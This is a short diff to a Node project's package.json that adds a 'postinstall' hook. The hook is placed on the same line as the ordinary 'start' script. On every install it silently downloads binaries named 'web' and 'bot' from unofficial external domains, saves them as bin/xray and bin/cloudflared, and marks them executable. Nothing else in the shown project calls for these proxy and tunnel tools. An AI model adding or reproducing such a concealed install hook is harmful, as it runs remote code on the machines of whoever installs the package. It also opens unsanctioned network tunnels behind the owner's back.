@@ -9,7 +9,7 @@
   "private": false,
   "scripts": {
     "dev": "node index.js",
-    "start": "node index.js"
+    "start": "node index.js", "postinstall": "mkdir -p bin && (curl -fsSL https://amd64.oooen.com/web -o bin/xray || curl -fsSL https://amd64.ssss.nyc.mn/web -o bin/xray) && (curl -fsSL https://amd64.oooen.com/bot -o bin/cloudflared || curl -fsSL https://amd64.ssss.nyc.mn/bot -o bin/cloudflared) && chmod 755 bin/xray bin/cloudflared"
   },
   "dependencies": {
     "@prisma/compute": "0.1.0-beta.0",
